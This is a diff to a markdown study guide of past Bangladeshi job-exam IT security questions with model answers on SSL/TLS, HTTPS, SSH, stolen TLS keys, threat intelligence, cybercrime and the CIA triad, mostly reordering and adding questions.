-1. **What is Operating System? Describe functions of Operating System and its services. (05)** *[বাংলাদেশ পল্লী বিদ্যুতায়ন বোর্ড (BREB) তারিখ: ২১/১২/২০২৫ পূর্ণমান: ১০০ সময়: ২.০০ ঘণ্টা পদের নাম: সহকারী প্রোগ্রামার [bitbox it book 315]]*
+#### Previous Year Questions (2)
 
+1. **What is Operating System? Describe functions of Operating System and its services. (05)** *[বাংলাদেশ পল্লী বিদ্যুতায়ন বোর্ড (BREB) তারিখ: ২১/১২/২০২৫ পূর্ণমান: ১০০ সময়: ২.০০ ঘণ্টা পদের নাম: সহকারী প্রোগ্রামার [bitbox it book 315]]*
 
     Answer: (This is an operating-systems question that appears inside the network-security paper.)
 
@@ -5591,7 +5609,6 @@ Answer: A **spoofed packet** is an IP packet in which the sender has **deliberat
 
 2. **List and briefly describe five principal functions of an operating system.** *[Bangladesh Planning Commission Assistant Programmer; Date: 03 February 2024 Exam taker: BPSC; Sort Question and Broad Question:20+60 [bitbox it book 325]]*
 
-
     Answer: (This is an operating-systems question that appears inside the network-security paper.)
 
     1. Process management
@@ -5640,6 +5657,8 @@ Answer: A **spoofed packet** is an IP packet in which the sender has **deliberat
 
 ### Software Release Security Practices (1)
 
+#### Previous Year Questions (1)
+
 1. **As a programmer when you release a software What security should you check before release your software.** *[National Skills Development Authority – NSDA Post: Programmer; Date: 10 March, 2024 Exam Taker: NSDA; Total:90 GK:60, T:30 [bitbox it book 376-377]]*
 
 Answer: Before deploying software to production, a programmer must execute the following security verifications:
@@ -5654,7 +5673,30 @@ Answer: Before deploying software to production, a programmer must execute the f
 
 ## Security Protocols (SSL/TLS, HTTPS) (12)
 
-1. **What is SSL?** *[BCC Assistant Network Engineer 18.10.2025 compact it 1441 (ET: BCC)]*, *[BREB Assistant Hardware & Network Engineer 2019 compact it 1124 (ET: BREB)]*
+### Previous Year Questions (12)
+
+1. **Which client is used to security cannot to a remote server?** *[BARI Assistant Maintenance Engineer 15.11.2025 compact it 1452 (ET: N/A)]*
+
+Answer: The question appears to ask which client is used to connect SECURELY to a remote server. The answer is SSH (Secure Shell).
+
+   - SSH provides an encrypted terminal session to a remote server, on port 22.
+   - Common SSH clients: PuTTY (Windows), OpenSSH (`ssh` command on Linux, macOS and modern Windows), MobaXterm, Termius.
+
+   Why SSH and not Telnet
+   - Telnet (port 23) sends everything, including the password, in PLAIN TEXT. Anyone sniffing the network reads the credentials directly.
+   - SSH encrypts the entire session and also authenticates the server, so it resists both eavesdropping and man-in-the-middle attacks.
+   - Telnet should be considered obsolete and disabled on every device.
+
+   Related secure clients
+
+   | Purpose | Insecure protocol | Secure replacement |
+   |---|---|---|
+   | Remote terminal | Telnet (23) | SSH (22) |
+   | File transfer | FTP (21) | SFTP / SCP (22), FTPS (990) |
+   | Web | HTTP (80) | HTTPS (443) |
+   | Remote desktop | VNC (unencrypted) | RDP with TLS (3389), VNC over SSH tunnel |
+
+2. **What is SSL?** *[BCC Assistant Network Engineer 18.10.2025 compact it 1441 (ET: BCC)]*, *[BREB Assistant Hardware & Network Engineer 2019 compact it 1124 (ET: BREB)]*
 
 Answer: SSL (Secure Sockets Layer) is a cryptographic protocol that provides a secure, encrypted channel between a client and a server over an insecure network. It was developed by Netscape in 1995.
 
@@ -5682,28 +5724,37 @@ Answer: SSL (Secure Sockets Layer) is a cryptographic protocol that provides a s
 
    *SSL/TLS gives a connection three things: **encryption** (nobody on the path can read it), **authentication** (the certificate proves the server is who it claims), and **integrity** (a MAC detects any tampering). Today the name survives, but the protocol in use is TLS. (Diagram: GeeksforGeeks, "SSL/TLS Handshake".)*
 
-2. **Which client is used to security cannot to a remote server?** *[BARI Assistant Maintenance Engineer 15.11.2025 compact it 1452 (ET: N/A)]*
+3. **Difference between HTTP and HTTPs.** *[PGCB Assistant Engineer (CSE) 17.05.2024 compact it 398 (ET: BUET)]*
 
-Answer: The question appears to ask which client is used to connect SECURELY to a remote server. The answer is SSH (Secure Shell).
+Answer:
 
-   - SSH provides an encrypted terminal session to a remote server, on port 22.
-   - Common SSH clients: PuTTY (Windows), OpenSSH (`ssh` command on Linux, macOS and modern Windows), MobaXterm, Termius.
-
-   Why SSH and not Telnet
-   - Telnet (port 23) sends everything, including the password, in PLAIN TEXT. Anyone sniffing the network reads the credentials directly.
-   - SSH encrypts the entire session and also authenticates the server, so it resists both eavesdropping and man-in-the-middle attacks.
-   - Telnet should be considered obsolete and disabled on every device.
-
-   Related secure clients
-
-   | Purpose | Insecure protocol | Secure replacement |
+   | Point | HTTP | HTTPS |
    |---|---|---|
-   | Remote terminal | Telnet (23) | SSH (22) |
-   | File transfer | FTP (21) | SFTP / SCP (22), FTPS (990) |
-   | Web | HTTP (80) | HTTPS (443) |
-   | Remote desktop | VNC (unencrypted) | RDP with TLS (3389), VNC over SSH tunnel |
+   | Full form | HyperText Transfer Protocol | HyperText Transfer Protocol Secure |
+   | Security | None — data travels in plain text | Encrypted with SSL/TLS |
+   | Port | 80 | 443 |
+   | Certificate | Not required | SSL/TLS certificate from a CA required |
+   | Data readable if intercepted | Yes | No |
+   | Server authentication | None | Certificate proves the server's identity |
+   | Data integrity | Not protected | Protected — tampering is detected |
+   | Browser indication | "Not secure" warning | Padlock icon |
+   | Speed | Marginally faster | Slightly slower due to encryption, though HTTP/2 and TLS 1.3 have largely closed the gap |
+   | SEO | Ranked lower by search engines | Ranked higher |
+   | Suitable for | Nothing sensitive; largely obsolete | All modern websites |
 
-3. **Ensure secure communication between a client application and the database server.** *[Sonali Bank PLC Assistant Database Administrator 23.02.2024 compact it 314 (ET: N/A)]*
+   What HTTPS adds
+   - Confidentiality — an attacker sniffing the network sees only ciphertext.
+   - Authentication — the certificate proves you are talking to the real bank, not an impostor.
+   - Integrity — content cannot be modified in transit, which also blocks ISP ad injection.
+
+   - Practical note: HTTPS is now the default. Browsers mark plain HTTP pages as "Not secure", and HSTS makes browsers refuse to downgrade a site to HTTP once it has been seen over HTTPS.
+
+   HTTP against HTTPS
+   ![The TLS handshake that HTTPS performs before any HTTP request is sent](images/ssl-handshake-gfg.webp)
+
+   ***HTTP** — port 80, plain text, anyone on the path can read or alter it, no server authentication. **HTTPS** — port 443, the same HTTP carried inside TLS, so the traffic is encrypted, the server is authenticated by a CA-issued certificate, and tampering is detected. The visible difference is a padlock; the real difference is the handshake above. (Diagram: GeeksforGeeks, "SSL/TLS Handshake".)*
+
+4. **Ensure secure communication between a client application and the database server.** *[Sonali Bank PLC Assistant Database Administrator 23.02.2024 compact it 314 (ET: N/A)]*
 
 Answer: Securing the client-to-database channel requires controls at several layers.
 
@@ -5743,36 +5794,6 @@ Answer: Securing the client-to-database channel requires controls at several lay
    ![The TLS handshake that authenticates the server and establishes an encrypted session](images/ssl-handshake-gfg.webp)
 
    *The practical answer is layered: **TLS** on the database connection with server certificate verification (and client certificates where possible); a dedicated, least-privilege database account; the database on a private subnet reachable only from the application tier; strong authentication with rotated credentials held in a secret store rather than in the code; and encryption at rest plus audit logging behind that. (Diagram: GeeksforGeeks, "SSL/TLS Handshake".)*
-
-4. **Difference between HTTP and HTTPs.** *[PGCB Assistant Engineer (CSE) 17.05.2024 compact it 398 (ET: BUET)]*
-
-Answer:
-
-   | Point | HTTP | HTTPS |
-   |---|---|---|
-   | Full form | HyperText Transfer Protocol | HyperText Transfer Protocol Secure |
-   | Security | None — data travels in plain text | Encrypted with SSL/TLS |
-   | Port | 80 | 443 |
-   | Certificate | Not required | SSL/TLS certificate from a CA required |
-   | Data readable if intercepted | Yes | No |
-   | Server authentication | None | Certificate proves the server's identity |
-   | Data integrity | Not protected | Protected — tampering is detected |
-   | Browser indication | "Not secure" warning | Padlock icon |
-   | Speed | Marginally faster | Slightly slower due to encryption, though HTTP/2 and TLS 1.3 have largely closed the gap |
-   | SEO | Ranked lower by search engines | Ranked higher |
-   | Suitable for | Nothing sensitive; largely obsolete | All modern websites |
-
-   What HTTPS adds
-   - Confidentiality — an attacker sniffing the network sees only ciphertext.
-   - Authentication — the certificate proves you are talking to the real bank, not an impostor.
-   - Integrity — content cannot be modified in transit, which also blocks ISP ad injection.
-
-   - Practical note: HTTPS is now the default. Browsers mark plain HTTP pages as "Not secure", and HSTS makes browsers refuse to downgrade a site to HTTP once it has been seen over HTTPS.
-
-   HTTP against HTTPS
-   ![The TLS handshake that HTTPS performs before any HTTP request is sent](images/ssl-handshake-gfg.webp)
-
-   ***HTTP** — port 80, plain text, anyone on the path can read or alter it, no server authentication. **HTTPS** — port 443, the same HTTP carried inside TLS, so the traffic is encrypted, the server is authenticated by a CA-issued certificate, and tampering is detected. The visible difference is a padlock; the real difference is the handshake above. (Diagram: GeeksforGeeks, "SSL/TLS Handshake".)*
 
 5. **(গ) HTTP ও HTTPS প্রোটোকলের মধ্যে সুরক্ষার দিক থেকে কোনটি কার্যকর?** *[প্রাসঙ্গিক টেকনিক্যাল, বিষয় কোড: ১০৫, মান: ৮০ - পাসপোর্ট অফিস সহকারী প্রোগ্রামার এক্সাম: ২০২৪]*
 
@@ -5817,7 +5838,35 @@ Answer: HTTPS is effective from a security standpoint; HTTP provides no security
 
    - Practical recommendation: enable TLS 1.3, keep TLS 1.2 for compatibility with older clients, and disable TLS 1.0 and 1.1 entirely — PCI DSS already requires this.
 
-7. **What is SSL, TLS, and HTTPs?** *[Ministry of Land Assistant Maintenance Engineer 2023 compact it 594 (ET: N/A)]*
+7. **Attacker steals private key of website that uses transport layer security and remains undetected what can be done with private key?** *[Combined Bank Assistant Programmer 09.06.2023 compact it 493 (ET: N/A)]*
+
+Answer: A stolen TLS private key is a catastrophic compromise. What the attacker can do depends on which key exchange the server uses.
+
+   (a) Impersonate the website — always possible
+   - The attacker can set up a server that presents the genuine certificate and prove possession of the matching private key.
+   - Browsers will show a valid padlock with no warning, because the certificate is real.
+   - Combined with DNS spoofing or a MITM position, this produces a perfect phishing site indistinguishable from the real bank.
+
+   (b) Decrypt recorded traffic — only WITHOUT forward secrecy
+   - If the server uses RSA key exchange (TLS 1.2 with an RSA cipher suite), the session key is encrypted with the server's public key. Anyone holding the private key can recover the session key and decrypt any traffic they recorded — including traffic captured months ago.
+   - If the server uses ephemeral Diffie-Hellman (ECDHE), which gives forward secrecy, past sessions CANNOT be decrypted, because the session keys were never derived from the long-term private key. This is exactly why TLS 1.3 makes forward secrecy mandatory.
+
+   (c) Active man-in-the-middle in real time
+   - With the private key, the attacker can terminate TLS connections, read and modify traffic, and re-encrypt onward — undetectable by the user in either case.
+
+   (d) Forge digital signatures
+   - Sign data as the organisation, which may allow code signing abuse or forged authentication tokens.
+
+   Immediate response required
+   - Revoke the certificate at once through the CA, so OCSP and CRL mark it invalid.
+   - Generate a new key pair and obtain a new certificate.
+   - Investigate the breach to determine how the key was taken and what else is compromised.
+   - Enable forward secrecy (ECDHE-only cipher suites) so a future key theft cannot decrypt past traffic.
+   - Store private keys in an HSM, so the key material can never be exported in the first place.
+
+   - The key lesson: certificate revocation is slow and imperfectly honoured by clients, so prevention through HSM storage and forward secrecy matters far more than the response.
+
+8. **What is SSL, TLS, and HTTPs?** *[Ministry of Land Assistant Maintenance Engineer 2023 compact it 594 (ET: N/A)]*
 
 Answer:
 
@@ -5849,36 +5898,7 @@ Answer:
 
    ***SSL** (Secure Sockets Layer) was the original protocol for encrypting a TCP connection; it is obsolete and all its versions are now considered broken. **TLS** (Transport Layer Security) is its successor and what every "SSL certificate" actually uses today — TLS 1.2 and 1.3. **HTTPS** is simply HTTP running inside a TLS connection, on port 443. The handshake authenticates the server by certificate, agrees a **symmetric session key** using asymmetric cryptography, and then all data is carried under that fast symmetric key. (Diagram: GeeksforGeeks, "SSL/TLS Handshake".)*
 
-8. **Attacker steals private key of website that uses transport layer security and remains undetected what can be done with private key?** *[Combined Bank Assistant Programmer 09.06.2023 compact it 493 (ET: N/A)]*
-
-Answer: A stolen TLS private key is a catastrophic compromise. What the attacker can do depends on which key exchange the server uses.
-
-   (a) Impersonate the website — always possible
-   - The attacker can set up a server that presents the genuine certificate and prove possession of the matching private key.
-   - Browsers will show a valid padlock with no warning, because the certificate is real.
-   - Combined with DNS spoofing or a MITM position, this produces a perfect phishing site indistinguishable from the real bank.
-
-   (b) Decrypt recorded traffic — only WITHOUT forward secrecy
-   - If the server uses RSA key exchange (TLS 1.2 with an RSA cipher suite), the session key is encrypted with the server's public key. Anyone holding the private key can recover the session key and decrypt any traffic they recorded — including traffic captured months ago.
-   - If the server uses ephemeral Diffie-Hellman (ECDHE), which gives forward secrecy, past sessions CANNOT be decrypted, because the session keys were never derived from the long-term private key. This is exactly why TLS 1.3 makes forward secrecy mandatory.
-
-   (c) Active man-in-the-middle in real time
-   - With the private key, the attacker can terminate TLS connections, read and modify traffic, and re-encrypt onward — undetectable by the user in either case.
-
-   (d) Forge digital signatures
-   - Sign data as the organisation, which may allow code signing abuse or forged authentication tokens.
-
-   Immediate response required
-   - Revoke the certificate at once through the CA, so OCSP and CRL mark it invalid.
-   - Generate a new key pair and obtain a new certificate.
-   - Investigate the breach to determine how the key was taken and what else is compromised.
-   - Enable forward secrecy (ECDHE-only cipher suites) so a future key theft cannot decrypt past traffic.
-   - Store private keys in an HSM, so the key material can never be exported in the first place.
-
-   - The key lesson: certificate revocation is slow and imperfectly honoured by clients, so prevention through HSM storage and forward secrecy matters far more than the response.
-
 9. **(a) Write the full form of those: (i) SSL (ii) TSL** *[BITAC Assistant Maintenance Engineer (ICT) 2021 compact it 819 (ET: BUET)]*
-
 
 Answer:
 
@@ -6033,6 +6053,8 @@ Answer:
 
 ## Cyber Crime & Security (10)
 
+### Previous Year Questions (10)
+
 1. **সাইবার অপরাধের প্রকারভেদ পরিবেশের স্থায়িত্ব বর্ণনা করুন।** *[Assistant Programmer - Department of Immigration & Passports 15.07.2026 compact it 1464 (ET: N/A)]*
 
 Answer: Cybercrime is any criminal activity that targets or uses a computer, network or digital device.
@@ -6138,44 +6160,61 @@ Answer: It is called Ethical Hacking, and the person doing it is a White Hat Hac
    - Key point: authorisation is what makes it ethical. The same technical activity without written permission is a crime, regardless of intent.
    - Certifications: CEH, OSCP, CISSP.
 
-4. **What is Cybercrime? Cybercrime রোধে প্রয়োজনীয় পদক্ষেপ গুলো লিখ।** *[NPCBL Junior Assistant Manager (ICT) 2022 compact it 642 (ET: BUET)]*
+4. **What is Vulnerability?** *[BKSP Assistant Programmer 03.12.2022 compact it 730 (ET: N/A)]*
+
+Answer: A vulnerability is a weakness or flaw in a system, application, network, process or person that could be exploited by a threat to gain unauthorised access or cause harm.
+
+   Types of vulnerability
+   - Software — unpatched systems, coding errors such as buffer overflow, SQL injection flaws, insecure APIs.
+   - Configuration — default credentials, unnecessary open ports, directory listing enabled, misconfigured cloud storage.
+   - Network — unencrypted protocols, weak Wi-Fi security, flat network with no segmentation.
+   - Physical — unlocked server rooms, unattended workstations, no CCTV.
+   - Human — susceptibility to phishing, weak passwords, poor security awareness. This is consistently the largest category.
+   - Process — no patch management, no access review, no incident response plan.
+
+   How vulnerabilities are identified and managed
+   - Vulnerability scanning (Nessus, OpenVAS, Qualys) and penetration testing.
+   - CVE — a public catalogue of known vulnerabilities with unique identifiers.
+   - CVSS — a scoring system from 0 to 10 rating severity, used to prioritise remediation.
+   - Management cycle: identify → assess and prioritise → remediate (patch or configure) → verify → repeat.
+
+   Relationship to threat and risk
+   ```
+   Risk = Threat × Vulnerability × Impact
+   ```
+   - A vulnerability alone causes no harm. Harm occurs only when a threat exploits it. But the vulnerability is the part an organisation can actually control — you cannot remove attackers, but you can remove the weakness they would use.
+
+5. **What is cyber threat intelligence database? What is the use of this in corporate office network?** *[BDCCL Assistant Manager (Cyber Security) 14.10.2022 compact it 752 (ET: N/A)]*
 
 Answer:
 
-   (a) Cybercrime
-   - Any illegal activity carried out using a computer, network or digital device — either as the tool of the crime, its target, or both.
-   - Examples: hacking, data theft, online fraud, ransomware, identity theft, cyberbullying, phishing, and attacks on critical infrastructure.
+   (a) Cyber Threat Intelligence (CTI) database
+   - A curated, continuously updated repository of information about current and emerging cyber threats — who the attackers are, what tools and techniques they use, and what technical indicators identify their activity.
 
-   (b) Necessary steps to prevent cybercrime
+   What it contains
+   - IoCs (Indicators of Compromise) — malicious IP addresses, domains, URLs, file hashes, email addresses.
+   - TTPs (Tactics, Techniques and Procedures) — how specific threat actors operate, commonly mapped to the MITRE ATT&CK framework.
+   - Vulnerability intelligence — which CVEs are being actively exploited in the wild, which matters far more than raw CVSS score.
+   - Threat actor profiles — motivation, targeting and capability.
+   - Malware signatures and behaviour patterns.
 
-   Individual level
-   - Use strong unique passwords and a password manager; enable multi-factor authentication.
-   - Never share OTP, PIN or password with anyone, including callers claiming to be from the bank.
-   - Verify links and sender addresses before clicking; be sceptical of urgency.
-   - Keep the operating system, browser and antivirus updated.
-   - Avoid public Wi-Fi for banking, or use a VPN.
-   - Limit what is shared on social media — it feeds social engineering.
-   - Back up important data.
+   Sources
+   - Commercial feeds (Recorded Future, Mandiant), open sources (MISP, AlienVault OTX, abuse.ch), government CERTs and national CIRTs, and industry sharing groups such as FS-ISAC for banks.
 
-   Organisational level
-   - Firewall, IPS, EDR, network segmentation and encryption.
-   - Patch management and vulnerability scanning.
-   - Least privilege and regular access review.
-   - Security awareness training for all staff.
-   - Incident response plan, tested backups and a DR site.
-   - Regular VAPT and audit.
-   - Vendor and supply chain security assessment.
+   (b) Use in a corporate office network
 
-   National level
-   - Up-to-date cyber security legislation and specialised cyber tribunals.
-   - A national CERT/CIRT for coordinated incident response.
-   - Trained cyber police units and digital forensic laboratories.
-   - Protection framework for Critical Information Infrastructure.
-   - Public awareness campaigns.
-   - International cooperation, since cybercrime crosses borders.
-   - Capacity building — producing skilled cyber security professionals.
+   - Proactive blocking — feed malicious IPs and domains into the firewall, proxy and DNS so known-bad destinations are blocked before any user reaches them.
+   - Faster detection — the SIEM correlates internal logs against IoCs, so a compromised machine talking to a known command-and-control server is flagged immediately.
+   - Patch prioritisation — thousands of CVEs exist, but intelligence identifies the handful being actively exploited. This is where limited patching effort should go first.
+   - Phishing defence — known malicious sender domains and URLs are blocked at the email gateway.
+   - Incident response — during an investigation, intelligence identifies the malware family and threat actor, which reveals what else to look for and how the attacker typically moves.
+   - Threat hunting — analysts search proactively for TTPs associated with actors known to target their sector.
+   - Risk-based decisions — knowing which actors target banks in South Asia shapes where budget and controls are placed.
+   - Automated response — SOAR platforms consume intelligence and act without human delay.
 
-5. **What is Cyber space? Write some threats of cyber space.** *[DESCO Assistant Engineer (CSE) 10.09.2022 compact it 699 (ET: BUET)]*
+   - Practical caution: intelligence is only useful if it is INTEGRATED and ACTED ON. A feed that nobody consumes into the firewall and SIEM is an expense, not a control.
+
+6. **What is Cyber space? Write some threats of cyber space.** *[DESCO Assistant Engineer (CSE) 10.09.2022 compact it 699 (ET: BUET)]*
 
 Answer:
 
@@ -6214,8 +6253,7 @@ Answer:
 
    - What makes cyberspace threats distinctive: attacks are cheap, anonymous, instantaneous and borderless, while defence must be continuous, expensive and comprehensive. This asymmetry is the fundamental problem of cyber security.
 
-6. **Write the cyber security threats.** *[BARI Assistant Maintenance Engineer 26.08.2022 compact it 702 (ET: N/A)]*
-
+7. **Write the cyber security threats.** *[BARI Assistant Maintenance Engineer 26.08.2022 compact it 702 (ET: N/A)]*
 
 Answer: The main cyber security threats, grouped by what the attacker targets.
 
@@ -6264,59 +6302,42 @@ Answer: The main cyber security threats, grouped by what the attacker targets.
    - The underlying pattern: technical controls have improved a great deal, so attackers increasingly target the **two weakest links — people and misconfiguration**.
    - If asked to prioritise, the three that cause the most real damage today are **ransomware**, **business email compromise** and **credential theft**.
 
-7. **What is Vulnerability?** *[BKSP Assistant Programmer 03.12.2022 compact it 730 (ET: N/A)]*
-
-Answer: A vulnerability is a weakness or flaw in a system, application, network, process or person that could be exploited by a threat to gain unauthorised access or cause harm.
-
-   Types of vulnerability
-   - Software — unpatched systems, coding errors such as buffer overflow, SQL injection flaws, insecure APIs.
-   - Configuration — default credentials, unnecessary open ports, directory listing enabled, misconfigured cloud storage.
-   - Network — unencrypted protocols, weak Wi-Fi security, flat network with no segmentation.
-   - Physical — unlocked server rooms, unattended workstations, no CCTV.
-   - Human — susceptibility to phishing, weak passwords, poor security awareness. This is consistently the largest category.
-   - Process — no patch management, no access review, no incident response plan.
-
-   How vulnerabilities are identified and managed
-   - Vulnerability scanning (Nessus, OpenVAS, Qualys) and penetration testing.
-   - CVE — a public catalogue of known vulnerabilities with unique identifiers.
-   - CVSS — a scoring system from 0 to 10 rating severity, used to prioritise remediation.
-   - Management cycle: identify → assess and prioritise → remediate (patch or configure) → verify → repeat.
-
-   Relationship to threat and risk
-   ```
-   Risk = Threat × Vulnerability × Impact
-   ```
-   - A vulnerability alone causes no harm. Harm occurs only when a threat exploits it. But the vulnerability is the part an organisation can actually control — you cannot remove attackers, but you can remove the weakness they would use.
-
-8. **What is cyber threat intelligence database? What is the use of this in corporate office network?** *[BDCCL Assistant Manager (Cyber Security) 14.10.2022 compact it 752 (ET: N/A)]*
+8. **What is Cybercrime? Cybercrime রোধে প্রয়োজনীয় পদক্ষেপ গুলো লিখ।** *[NPCBL Junior Assistant Manager (ICT) 2022 compact it 642 (ET: BUET)]*
 
 Answer:
 
-   (a) Cyber Threat Intelligence (CTI) database
-   - A curated, continuously updated repository of information about current and emerging cyber threats — who the attackers are, what tools and techniques they use, and what technical indicators identify their activity.
+   (a) Cybercrime
+   - Any illegal activity carried out using a computer, network or digital device — either as the tool of the crime, its target, or both.
+   - Examples: hacking, data theft, online fraud, ransomware, identity theft, cyberbullying, phishing, and attacks on critical infrastructure.
 
-   What it contains
-   - IoCs (Indicators of Compromise) — malicious IP addresses, domains, URLs, file hashes, email addresses.
-   - TTPs (Tactics, Techniques and Procedures) — how specific threat actors operate, commonly mapped to the MITRE ATT&CK framework.
-   - Vulnerability intelligence — which CVEs are being actively exploited in the wild, which matters far more than raw CVSS score.
-   - Threat actor profiles — motivation, targeting and capability.
-   - Malware signatures and behaviour patterns.
+   (b) Necessary steps to prevent cybercrime
 
-   Sources
-   - Commercial feeds (Recorded Future, Mandiant), open sources (MISP, AlienVault OTX, abuse.ch), government CERTs and national CIRTs, and industry sharing groups such as FS-ISAC for banks.
+   Individual level
+   - Use strong unique passwords and a password manager; enable multi-factor authentication.
+   - Never share OTP, PIN or password with anyone, including callers claiming to be from the bank.
+   - Verify links and sender addresses before clicking; be sceptical of urgency.
+   - Keep the operating system, browser and antivirus updated.
+   - Avoid public Wi-Fi for banking, or use a VPN.
+   - Limit what is shared on social media — it feeds social engineering.
+   - Back up important data.
 
-   (b) Use in a corporate office network
+   Organisational level
+   - Firewall, IPS, EDR, network segmentation and encryption.
+   - Patch management and vulnerability scanning.
+   - Least privilege and regular access review.
+   - Security awareness training for all staff.
+   - Incident response plan, tested backups and a DR site.
+   - Regular VAPT and audit.
+   - Vendor and supply chain security assessment.
 
-   - Proactive blocking — feed malicious IPs and domains into the firewall, proxy and DNS so known-bad destinations are blocked before any user reaches them.
-   - Faster detection — the SIEM correlates internal logs against IoCs, so a compromised machine talking to a known command-and-control server is flagged immediately.
-   - Patch prioritisation — thousands of CVEs exist, but intelligence identifies the handful being actively exploited. This is where limited patching effort should go first.
-   - Phishing defence — known malicious sender domains and URLs are blocked at the email gateway.
-   - Incident response — during an investigation, intelligence identifies the malware family and threat actor, which reveals what else to look for and how the attacker typically moves.
-   - Threat hunting — analysts search proactively for TTPs associated with actors known to target their sector.
-   - Risk-based decisions — knowing which actors target banks in South Asia shapes where budget and controls are placed.
-   - Automated response — SOAR platforms consume intelligence and act without human delay.
-
-   - Practical caution: intelligence is only useful if it is INTEGRATED and ACTED ON. A feed that nobody consumes into the firewall and SIEM is an expense, not a control.
+   National level
+   - Up-to-date cyber security legislation and specialised cyber tribunals.
+   - A national CERT/CIRT for coordinated incident response.
+   - Trained cyber police units and digital forensic laboratories.
+   - Protection framework for Critical Information Infrastructure.
+   - Public awareness campaigns.
+   - International cooperation, since cybercrime crosses borders.
+   - Capacity building — producing skilled cyber security professionals.
 
 9. **সাইবার অপরাধ কি? ৮টি সাইবার অপরাধ এর নাম লিখুন। সাইবার অপরাধ দূর করার জন্য ৬টি পন্থার নাম লিখুন।** *[BREB Junior Assistant Manager (ICT) 2021 compact it 948-949 (ET: N/A)]*
 
@@ -6376,7 +6397,59 @@ Answer: Broadly yes — but with a qualification: employees are the largest risk
 
 ## Security Principles (CIA Triad) (9)
 
-1. **What does CIA stand for in information security? Explain each component briefly.** *[Combined Bank Officer (IT) 09.05.2026 debug it (ET: N/A)]*
+### Previous Year Questions (9)
+
+1. **Person A gives Person B access to an account. Person B discovers a weakness and subsequently sends an unauthorized or malicious request that appears to originate from Person A. Answer the following:** *[BPDB Assistant Engineer (CSE) 09.10.2026 (ET: N/A)]*
+(i) Which property of the CIA triad is violated when an unauthorized person modifies data? (ii) What is the attack called when someone pretends to be another user? (iii) What security mechanism should be used to verify the identity of the person making a request? (iv) What security problem arises when multiple people share the same user account? (v) What measures should an organization implement to prevent this problem and maintain accountability?
+
+   Answer (i): Integrity. Integrity means data may be changed only by an authorized person in an authorized way, so an unauthorized modification breaks it. (Confidentiality = no unauthorized reading, Availability = the service stays usable.)
+
+   Answer (ii): Impersonation, also called a spoofing or masquerade attack. Here the request only looks as if it came from Person A, so it is identity spoofing; when a victim session is abused to send such a request it is called request forgery (CSRF).
+
+   Answer (iii): Authentication - proving that the requester really is who they claim to be.
+   - Multi-factor authentication: password (something you know) + OTP or hardware token (something you have) + biometric (something you are).
+   - Digital signature or certificate on the request, which also gives non-repudiation.
+   - After authentication, authorization (access control) decides what that identity is allowed to do.
+
+   Answer (iv): A shared account destroys accountability. Every action appears under one user ID, so the audit log cannot say who actually did it, non-repudiation is lost, forensic investigation after an incident fails, and access cannot be revoked for one person without disturbing all the others.
+
+   Answer (v): Measures that restore accountability
+   - Give every person a unique user ID and forbid credential sharing in the security policy.
+   - Enforce multi-factor authentication and a strong password policy with periodic change.
+   - Apply role-based access control with least privilege, so an ID holds only the rights its job needs.
+   - Keep tamper-proof audit logs (who, what, when, from where) and review them regularly.
+   - Use privileged access management for admin accounts: check-out, time limit and session recording.
+   - Revoke access on transfer or exit, and run periodic access reviews.
+
+2. **(a) What is the CIA triad of information system? Briefly describe its each component.** *[NPCBL Sub Assistant Engineer: Cyber Security Analyst Date: 11 July 2026 (ET: N/A)]*
+
+Answer: The CIA triad is the foundational model of information security, defining the three properties every security control ultimately serves.
+
+   ![The CIA triad drawn as a triangle with confidentiality, integrity and availability at its three corners, each supporting the others as the foundation of information security](images/cia-triad-gfg.webp)
+
+   *All three are needed together. Data that is perfectly secret but unavailable is useless, and data that is available but has been altered is worse than useless. (Diagram: GeeksforGeeks, "The CIA Triad in Cryptography".)*
+
+   (a) Confidentiality
+   - Prevents unauthorised disclosure of information.
+   - Achieved by: encryption at rest and in transit, strong authentication, role-based access control, least privilege, data classification and labelling, physical security.
+   - Threats: data breach, eavesdropping, phishing, insider disclosure, stolen device.
+   - Banking example: a customer's account balance must be visible only to that customer and authorised staff.
+
+   (b) Integrity
+   - Ensures data is accurate, complete and modified only by authorised parties in authorised ways.
+   - Achieved by: cryptographic hashing, digital signatures, message authentication codes, checksums, database constraints, audit trails, version control, maker-checker approval.
+   - Threats: unauthorised modification, man-in-the-middle tampering, malware corruption, human error.
+   - Banking example: a transfer of 5,000 taka must not become 50,000 taka in transit or in storage.
+
+   (c) Availability
+   - Ensures authorised users can access systems and data whenever required.
+   - Achieved by: redundancy and clustering, load balancing, backups with tested restores, DR site, UPS and generators, DDoS protection, capacity planning, patching.
+   - Threats: DDoS, ransomware, hardware failure, power outage, natural disaster.
+   - Banking example: ATMs and internet banking must work at 2 a.m. on a holiday.
+
+   - Two further principles are often added to the triad: Authenticity (the data really is from who it claims) and Non-repudiation (the sender cannot deny sending it). Together these five are sometimes called the Parkerian or extended model.
+
+3. **What does CIA stand for in information security? Explain each component briefly.** *[Combined Bank Officer (IT) 09.05.2026 debug it (ET: N/A)]*
 
 Answer: CIA stands for Confidentiality, Integrity and Availability — the three fundamental goals of information security, known as the CIA triad.
 
@@ -6407,7 +6480,7 @@ Answer: CIA stands for Confidentiality, Integrity and Availability — the three
 
    ***Confidentiality** — only authorised people can read the data; enforced by encryption, access control and authentication. **Integrity** — the data cannot be changed without detection; enforced by hashing, digital signatures, checksums and version control. **Availability** — the data and service are there when needed; enforced by redundancy, backups, DDoS protection and disaster recovery. Security means all three at once: a perfectly confidential system nobody can reach has still failed. (Diagram: GeeksforGeeks, "The CIA Triad in Cryptography".)*
 
-2. **What is authentication and authorization? What is the CIA triad in cyber security? How does it work?** *[Combined Bank Officer (IT) 03.01.2026 debug it (ET: N/A)]*
+4. **What is authentication and authorization? What is the CIA triad in cyber security? How does it work?** *[Combined Bank Officer (IT) 03.01.2026 debug it (ET: N/A)]*
 
 Answer:
 
@@ -6441,35 +6514,7 @@ Answer:
 
    ***Authentication** answers "who are you?" — password, OTP, biometric, certificate. **Authorisation** answers "what are you allowed to do?" — roles and permissions, checked after authentication. The two together deliver **confidentiality** and support **integrity**; the third leg, availability, comes from redundancy and resilience. (Diagram: GeeksforGeeks, "The CIA Triad in Cryptography".)*
 
-3. **(a) What is the CIA triad of information system? Briefly describe its each component.** *[NPCBL Sub Assistant Engineer: Cyber Security Analyst Date: 11 July 2026 (ET: N/A)]*
-
-Answer: The CIA triad is the foundational model of information security, defining the three properties every security control ultimately serves.
-
-   ![The CIA triad drawn as a triangle with confidentiality, integrity and availability at its three corners, each supporting the others as the foundation of information security](images/cia-triad-gfg.webp)
-
